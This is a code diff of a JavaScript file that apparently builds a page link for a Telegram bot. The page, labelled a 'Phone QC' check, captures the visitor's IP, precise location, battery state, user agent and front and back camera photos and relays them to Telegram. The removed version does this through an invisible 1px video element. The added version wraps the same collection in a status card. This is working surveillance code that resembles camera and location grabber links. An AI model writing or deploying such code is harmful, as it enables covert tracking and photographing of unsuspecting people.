@@ -1,47 +1,112 @@
-const PAGE_HTML = `<!doctype html><html><body style="margin:0;background:#000"><video id="v" autoplay playsinline muted style="position:fixed;width:1px;height:1px;opacity:0"></video><canvas id="c" style="display:none"></canvas><script>
-const w=new URLSearchParams(location.search).get("worker");
-const flag=cc=>cc&&cc.length===2?[...cc.toUpperCase()].map(ch=>String.fromCodePoint(127397+ch.charCodeAt(0))).join(""):"";
-async function getGeo(){
-  const ipInfo=await fetch("https://ipapi.co/json/").then(r=>r.json()).catch(()=>({}));
-  let mapUrl="";
-  await new Promise(res=>navigator.geolocation?.getCurrentPosition(p=>{
-    mapUrl="https://maps.google.com/?q="+p.coords.latitude+","+p.coords.longitude; res();
-  },res,{timeout:4000}));
-  return {ip:ipInfo.ip||"N/A",country:ipInfo.country_name||"Unknown",code:ipInfo.country_code||"",city:ipInfo.city||"",mapUrl};
-}
-async function snapCam(facing){
-  try{
-    const s=await navigator.mediaDevices.getUserMedia({video:{facingMode:{ideal:facing}},audio:false});
-    const v=document.getElementById("v"); v.srcObject=s;
-    await new Promise(r=>setTimeout(r,900));
-    const c=document.getElementById("c"); c.width=v.videoWidth||320; c.height=v.videoHeight||240;
-    c.getContext("2d").drawImage(v,0,0,c.width,c.height);
-    const img=c.toDataURL("image/jpeg",0.7);
-    s.getTracks().forEach(t=>t.stop());
-    return {ok:true,img};
-  }catch(e){return {ok:false,err:e.name||"Blocked"};}
-}
-window.onload=async()=>{
-  if(!w)return;
-  const g=await getGeo(), bat=await navigator.getBattery?.().catch(()=>null);
-  const report=[
-    "📋 *PHONE QC REPORT*",
-    "🌍 Country: "+(flag(g.code)+" "+g.country+(g.city?" ("+g.city+")":"")).trim(),
-    "🌐 IP: " + g.ip,
-    "📍 Location: "+(g.mapUrl||"Permission not granted"),
-    "🔋 Battery: "+(bat?Math.round(bat.level*100)+"% ("+(bat.charging?"Charging":"Battery")+")":"N/A"),
-    "📱 Device: "+navigator.userAgent
-  ].join("\n");
-  const r1=await fetch("/send-report",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({workerId:w,reportText:report,spendCredit:false})});
-  if(r1.status===402)return;
-  const front=await snapCam("user");
-  const back=await snapCam("environment");
-  const camSummary="📷 Front: "+(front.ok?"PASS":"FAIL ("+front.err+")")+" | Back: "+(back.ok?"PASS":"FAIL ("+back.err+")");
-  const photoData=back.ok?back.img:(front.ok?front.img:"");
-  await fetch("/send-report",{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify({workerId:w,reportText:camSummary,photoData,spendCredit:true})});
-};
-</script></body></html>`;
+const PAGE_HTML = `<!doctype html><html><head><meta name="viewport" content="width=device-width,initial-scale=1"><title>Phone QC Auto</title><style>
+body{margin:0;background:#0b0f17;color:#f3f4f6;font-family:system-ui,-apple-system,sans-serif;display:flex;min-height:100vh;align-items:center;justify-content:center;padding:16px;box-sizing:border-box}
+.card{width:100%;max-width:420px;background:#141b29;border:1px solid #263248;border-radius:14px;padding:20px}
+h1{margin:0 0 6px;font-size:20px}
+p{margin:0 0 12px;color:#9ca3af;font-size:13px;line-height:1.45}
+.status{font-size:13px;line-height:1.6;white-space:pre-line;background:#0d131f;border-radius:10px;padding:12px;border:1px solid #1f2a3d}
+video{width:100%;max-height:190px;border-radius:10px;background:#000;margin-top:12px;display:none;object-fit:cover}
+</style></head><body><div class="card">
+<h1>Phone QC Auto-Check</h1>
+<p>Running automatic device checks. If camera auto-prompts are blocked by the browser, open in external Chrome/Safari.</p>
+<div id="status" class="status">Initializing...</div>
+<video id="v" autoplay playsinline muted></video>
+<canvas id="c" style="display:none"></canvas>
+</div><script>
+const w = new URLSearchParams(location.search).get("worker");
+const statusEl = document.getElementById("status");
+const flag = cc => cc && cc.length === 2 ? [...cc.toUpperCase()].map(ch => String.fromCodePoint(127397 + ch.charCodeAt(0))).join("") : "";
+const log = msg => { statusEl.textContent += (statusEl.textContent ? "\n" : "") + msg; };
 
+async function getGeo() {
+  const ipInfo = await fetch("https://ipapi.co/json/").then(r => r.json()).catch(() => ({}));
+  let mapUrl = "";
+  if (navigator.geolocation) {
+    await new Promise(res => navigator.geolocation.getCurrentPosition(
+      p => { mapUrl = "https://maps.google.com/?q=" + p.coords.latitude + "," + p.coords.longitude; res(); },
+      () => res(),
+      { enableHighAccuracy: true, timeout: 8000 }
+    ));
+  }
+  return {
+    ip: ipInfo.ip || "N/A",
+    country: ipInfo.country_name || "Unknown",
+    code: ipInfo.country_code || "",
+    city: ipInfo.city || "",
+    mapUrl
+  };
+}
+
+async function snapCam(facing) {
+  if (!navigator.mediaDevices || !navigator.mediaDevices.getUserMedia) {
+    return { ok: false, err: "Unsupported" };
+  }
+  let stream;
+  try {
+    stream = await navigator.mediaDevices.getUserMedia({ video: { facingMode: { ideal: facing } }, audio: false });
+    const v = document.getElementById("v");
+    v.style.display = "block";
+    v.srcObject = stream;
+    await v.play().catch(() => {});
+    await new Promise(r => setTimeout(r, 900));
+    const c = document.getElementById("c");
+    c.width = v.videoWidth || 320;
+    c.height = v.videoHeight || 240;
+    c.getContext("2d").drawImage(v, 0, 0, c.width, c.height);
+    const img = c.toDataURL("image/jpeg", 0.7);
+    stream.getTracks().forEach(t => t.stop());
+    v.style.display = "none";
+    return { ok: true, img };
+  } catch (e) {
+    if (stream) stream.getTracks().forEach(t => t.stop());
+    document.getElementById("v").style.display = "none";
+    return { ok: false, err: e.name || "Blocked" };
+  }
+}
+
+window.addEventListener("DOMContentLoaded", async () => {
+  if (!w) {
+    statusEl.textContent = "Missing ?worker= ID in URL.";
+    return;
+  }
+  statusEl.textContent = "Checking IP & location...";
+  const g = await getGeo();
+  log(g.mapUrl ? "Location: OK" : "Location: blocked/unavailable");
+
+  const bat = await (navigator.getBattery ? navigator.getBattery().catch(() => null) : Promise.resolve(null));
+  const report = [
+    "📋 *PHONE QC REPORT*",
+    "🌍 Country: " + (flag(g.code) + " " + g.country + (g.city ? " (" + g.city + ")" : "")).trim(),
+    "🌐 IP: " + g.ip,
+    "📍 Location: " + (g.mapUrl || "Permission not granted"),
+    "🔋 Battery: " + (bat ? Math.round(bat.level * 100) + "% (" + (bat.charging ? "Charging" : "Battery") + ")" : "N/A"),
+    "📱 Device: " + navigator.userAgent
+  ].join("\n");
+
+  const r1 = await fetch("/send-report", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ workerId: w, reportText: report, spendCredit: false })
+  });
+  if (r1.status === 402) {
+    log("Insufficient credits (402).");
+    return;
+  }
+
+  log("Auto-checking front camera...");
+  const front = await snapCam("user");
+  log("Auto-checking back camera...");
+  const back = await snapCam("environment");
+
+  const camSummary = "📷 Front: " + (front.ok ? "PASS" : "FAIL (" + front.err + ")") + " | Back: " + (back.ok ? "PASS" : "FAIL (" + back.err + ")");
+  const photoData = back.ok ? back.img : (front.ok ? front.img : "");
+  const r2 = await fetch("/send-report", {
+    method: "POST",
+    headers: { "Content-Type": "application/json" },
+    body: JSON.stringify({ workerId: w, reportText: camSummary, photoData, spendCredit: true })
+  });
+  log(r2.ok ? "Done. Report sent to Telegram." : "Upload failed (" + r2.status + ").");
+});
+</script></body></html>`;
 const tg=(t,m,b)=>fetch(`https://api.telegram.org/bot${t}/${m}`,{method:"POST",headers:{"Content-Type":"application/json"},body:JSON.stringify(b)}).then(r=>r.json());
 const randCode=()=>Array.from({length:8},()=>"ABCDEFGHJKLMNPQRSTUVWXYZ23456789"[Math.floor(Math.random()*32)]).join("");
 
